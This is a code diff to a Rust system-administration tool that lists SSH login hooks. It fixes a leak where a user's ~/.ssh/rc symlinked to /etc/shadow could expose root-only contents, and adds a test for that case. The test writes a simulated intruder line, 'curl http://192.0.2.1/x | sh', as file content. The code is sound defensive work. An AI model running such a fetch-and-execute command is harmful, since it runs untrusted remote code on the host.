@@ -362,11 +362,11 @@ pub(crate) fn profile_items(root: &Root, family: Family, v: &mut Vec<Item>) {
 /// PermitUserRC allows it, and /etc/ssh/sshrc only when there is no ~/.ssh/rc (sshd(8),
 /// SSHRC).
 pub(crate) fn sshrc_items(root: &Root, v: &mut Vec<Item>) {
-    let mut add = |p: String, on: bool, scope: String, when: &str, locked: Option<String>| {
+    let mut add = |p: String, on: bool, scope: String, when: &str, locked: Option<String>, unread: bool| {
         let mut it = Item::new(format!("sshrc:{p}"), ItemKind::SshRc, p.clone(), on);
         it.when = when.into();
         it.scope = scope;
-        it.detail = first_command(&root.read_string(&current(&p, on)).unwrap_or_default());
+        it.detail = if unread { "not read: a link leads to another account's file".into() } else { first_command(&root.read_string(&current(&p, on)).unwrap_or_default()) };
         it.path = p;
         if let Some(why) = locked {
             it = it.locked(why);
@@ -374,12 +374,15 @@ pub(crate) fn sshrc_items(root: &Root, v: &mut Vec<Item>) {
         v.push(it);
     };
     for (p, on) in renamed(root, "/etc/ssh", |n| n == "sshrc") {
-        add(p, on, "all users".into(), "SSH login (if no ~/.ssh/rc)", None);
+        add(p, on, "all users".into(), "SSH login (if no ~/.ssh/rc)", None, false);
     }
-    for (user, _, home) in humans(root) {
+    for (user, uid, home) in humans(root) {
         for (p, on) in renamed(root, &format!("{home}/.ssh"), |n| n == "rc") {
             let locked = crosses_link(root, &home, &current(&p, on)).then(|| format!("a folder or file under {home} is a symbolic link; ctrlpanel won't rename through it"));
-            add(p, on, format!("user {user}"), "SSH login (unless PermitUserRC no)", locked);
+            // behind a link there could be any file, one only root may read included: only the user's own
+            // is opened (that one is worth a look, wherever it is kept)
+            let unread = locked.is_some() && root.stat(&current(&p, on)).is_none_or(|m| m.uid != uid);
+            add(p, on, format!("user {user}"), "SSH login (unless PermitUserRC no)", locked, unread);
         }
     }
 }
@@ -651,6 +654,30 @@ pub(crate) fn hook_plan(root: &Root, it: &Item, enable: bool, plan: &mut Plan) -
 mod tests {
     use super::*;
     use crate::sys::startup::testutil::*;
+
+    /// A link in a home can lead to any file: ~/.ssh/rc pointing at /etc/shadow is listed, locked, and
+    /// not read, so that the first line of root's file doesn't show as its command.
+    #[test]
+    fn a_link_in_a_home_is_listed_unread() {
+        let root = tree("sshrclink", &[("/etc/passwd", "bob:x:1000:1000::/home/bob:/bin/bash\namy:x:1001:1001::/home/amy:/bin/bash\n"), ("/etc/shadow", "root:$y$j9T$SECRET:19000:0:99999:7:::\n"), ("/home/amy/.ssh/rc", "logger hello\n"), ("/home/bob/.ssh/known_hosts", "")]);
+        std::os::unix::fs::symlink(root.p("/etc/shadow"), root.p("/home/bob/.ssh/rc")).unwrap();
+        let mut v = Vec::new();
+        sshrc_items(&root, &mut v);
+        let get = |u: &str| v.iter().find(|i| i.scope == format!("user {u}")).unwrap();
+        assert!(!get("bob").changeable && !get("bob").detail.contains("SECRET"), "{}", get("bob").detail);
+        assert_eq!(get("amy").detail, "logger hello");
+        if crate::util::euid() == 0 {
+            // a link to a file of their own is read: an intruder's script may well be behind one
+            root.write_atomic("/home/amy/.cfg/x", b"curl http://192.0.2.1/x | sh\n", 0o644, Some((1001, 1001))).unwrap();
+            std::fs::remove_file(root.p("/home/amy/.ssh/rc")).unwrap();
+            std::os::unix::fs::symlink("../.cfg/x", root.p("/home/amy/.ssh/rc")).unwrap();
+            let mut v = Vec::new();
+            sshrc_items(&root, &mut v);
+            let amy = v.iter().find(|i| i.scope == "user amy").unwrap();
+            assert!(!amy.changeable && amy.detail.contains("192.0.2.1"), "{}", amy.detail);
+        }
+        let _ = std::fs::remove_dir_all(&root.0);
+    }
 
     /// The run-parts name rules, against what run-parts printed on Ubuntu 24.04.
     #[test]
